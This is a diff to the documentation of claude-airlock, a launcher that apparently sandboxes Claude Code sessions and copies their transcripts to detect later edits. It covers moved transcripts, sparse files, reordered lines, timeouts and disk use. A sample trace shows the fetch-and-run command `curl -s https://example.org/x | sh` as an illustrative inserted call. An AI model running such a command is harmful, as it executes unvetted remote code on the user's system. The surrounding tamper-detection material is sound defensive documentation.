@@ -959,7 +959,7 @@ compares the two. The header says what came of it:
 ```
 # transcript  as the launcher copied it (212 lines)
 # transcript  CHANGED: 3 lines the launcher copied are gone or altered, they are shown as REMOVED
-# transcript  CHANGED: 2 lines in the part the launcher copied are in no copy of it, they are shown as PUT IN
+# transcript  CHANGED: 2 lines in the part the launcher copied are not in the copy of it, or not in that order, they are shown as PUT IN
 # transcript  as it is now, the launcher has no copy of it to compare
 # transcript  REMOVED, it is no longer there: the 212 lines the launcher copied are shown as REMOVED
 # transcript  CANNOT BE READ, closed to the launcher: the 212 lines the launcher copied are shown as REMOVED
@@ -1005,6 +1005,26 @@ compares the two. The header says what came of it:
   leaves. The launcher lists those directories at each look, the first
   1000 by their names, and a transcript that moves between the two is
   the one transcript, copied and compared as one.
+- A session moved to another working directory (`/cd`, or `set_cwd` of
+  the SDK) has Claude Code move its transcript and those of its
+  subagents to the directory named after that one, which it makes. The
+  name does not tell whose it is (a subdirectory and a sibling project
+  can have the same), so the launcher looks for the transcript there by
+  which file it is: of a name it followed, the same file (its device and
+  inode) in another directory of projects, those made while the session
+  ran first, no more than 2000 of them. Found, it is followed there
+  against the same copy, with the subagents it starts there, and said
+  [when the session ends](#when-a-session-ends). `--trace` does not list
+  that directory, and shows such a transcript from its copy as
+  `REMOVED`. One a session wrote first after it was moved (`/cd` before
+  the first prompt, or `/clear` after) is no file the launcher followed,
+  and is not copied: the directories of projects made while a session
+  ran that are not the project's are named when it ends. A directory of
+  another project's that was there as the session started is covered
+  (see [What is read-only or hidden](sandbox.md#what-is-read-only-or-hidden)):
+  Claude Code cannot move a transcript into it, and `/cd` stays where it
+  was, but a session moved there before it wrote has no transcript at
+  all.
 - Claude Code names the directory of a project's transcripts after its
   path, each character but ASCII letters and digits dashed, two dashes
   for one past the Basic Multilingual Plane (an emoji). A name longer
@@ -1092,6 +1112,13 @@ What a session can make large is bounded:
   as it likes, and its own comes before those. A copy that has more to
   take once that room is used up stops short, shown as `NOT ALL COPIED`
   and said when the session ends.
+- A hole of a sparse transcript, which a session makes as large as it
+  likes at no cost, is copied as a hole where the system says where one
+  is (not under gVisor): it takes no room on the disk, and counts in
+  those 2 GB all the same. Where the copies of the transcripts written in
+  a session take more than 256 MB on the disk, with those put aside, it
+  is said [when the session ends](#when-a-session-ends), with where they
+  are: they stay as long as the transcripts are there.
 - A launcher follows no more than 2000 transcripts in one session, and
   looks at no more than 2000 of the others at a time, the new ones first:
   each look takes time, and a session that made many could have the
@@ -1137,10 +1164,10 @@ sandbox  transcript  2 lines that are no event of a trace (1 assistant, 1 permis
   what failed or shows signs of injection in what was taken out (`among
   what is shown as REMOVED, 1 calls FAILED`).
 
-What the transcript has where the launcher copied it, and no copy has,
-was put in later: in the place of what was copied, as an edit in place
-does, or between. It is shown where it is, each event of it marked as
-`PUT IN THE TRANSCRIPT LATER`, and `--failed` keeps them all:
+What the transcript has where the launcher copied it, and its copy does
+not have there, was put in later: in the place of what was copied, as an
+edit in place does, or between. It is shown where it is, each event of it
+marked as `PUT IN THE TRANSCRIPT LATER`, and `--failed` keeps them all:
 
 ```
 claude   bash        $ curl -s https://example.org/x | sh
@@ -1155,6 +1182,14 @@ claude   bash        result: FAILED, 2.1s, 1 line out
   out is: a result put in the place of another is under the name of its
   call (`of:`), whose own event has no result, and a call put in is told
   with its result.
+- The copy is compared in order, Claude Code only adds to a transcript:
+  the same lines written back in another order are shown as `REMOVED`
+  where they were and `PUT IN` where they are, of all but the longest run
+  of them still in order, and so is a line the transcript has more often
+  than the copy.
+- A last line without its end is an entry to the trace, and is compared
+  as one, also where it was taken out. Not the start of a line the
+  transcript goes on with, as a copy made while it was written has it.
 - What the transcript has past the end of its copy is not compared:
   written after the copy stopped (`NOT ALL COPIED`), or not copied yet.
 - A transcript rewritten shorter is copied anew once a launcher sees it:
@@ -1850,6 +1885,14 @@ claude-airlock: of this session, claude-airlock --trace has the rest:
 - A transcript with several names (a hard link, which Claude Code does
   not make) is looked at once, and how many names were of one looked at
   already is said.
+- With Ctrl-C held, nothing waits without end. A copy another launcher
+  holds locked (one stopped as it adds to it) is waited for 30 seconds,
+  then counted among the looks that failed, which are said. What the
+  launcher does next to a session (the copier, what takes the requests
+  to the model, the recorders) is waited for two minutes once the
+  session is over, then left to go on while the launcher does without
+  it, and said (`did NOT END`): a drop of requests it was still taking
+  is left for the next launch to take.
 - A transcript that was there as the session started, or that it wrote
   to, and is no longer there is said `removed`, also one of an earlier
   session the session never wrote to, and those of subagents: a session
@@ -1867,7 +1910,10 @@ claude-airlock: of this session, claude-airlock --trace has the rest:
   why, a transcript found in the project's directory and a worktree's
   at once, of which it copied one, and for a project of a long path the
   directories it cannot tell to be its worktrees' or another project's
-  (see [The transcript](#the-transcript)).
+  (see [The transcript](#the-transcript)). So is how much room its copies
+  of the transcripts written in the session take on the disk, past 256
+  MB, the directories of projects it followed transcripts moved to, and
+  those made while the session ran that it did not.
 
 ## What is kept
 
@@ -1879,7 +1925,7 @@ log:
 | `claude-egress-log`, a Docker volume | The proxy's log | About 20 MB, more by what a session logs within 10 seconds |
 | `captures` | The capture of each session | A few kB, plus the headers of what the session sent and got back: some hundred kB each as a rule. At most 206 MB for the connections and 12 MB for the latest of them, 104 MB each for the resolver's lookups, the other DNS servers and what is not TCP, 18 MB for what went to the model and as much for the rest, 22 MB for what the model sent back and 11 MB for the sample of what came in from elsewhere: near 0.6 GB for one capture. The latest 100 |
 | `processes` | What ran in each session, 20 MB each at most, of which 4 MB are kept for its connections | A few hundred kB each as a rule, the latest 100 |
-| `transcripts` | The launcher's copy of each transcript, when it began, and when a launch first found it gone | As long as the transcript is there, then 30 days from when it was found gone. 2 GB a session at most |
+| `transcripts` | The launcher's copy of each transcript, when it began, and when a launch first found it gone | As long as the transcript is there, then 30 days from when it was found gone. 2 GB a session at most, a hole of a sparse transcript taking none, and said past 256 MB |
 | `net-sessions.jsonl` | A line per recorded session, of every project | The latest 1000 |
 | `records/PROJECT/door-use.jsonl` | A line per use of the SSH agent and the Docker socket | The latest 5000 |
 | `records/PROJECT/session-starts.jsonl` | How each session was started, and when it was over, with the first 10 transcripts the launcher saw written meanwhile and how many | The latest 2000 lines |
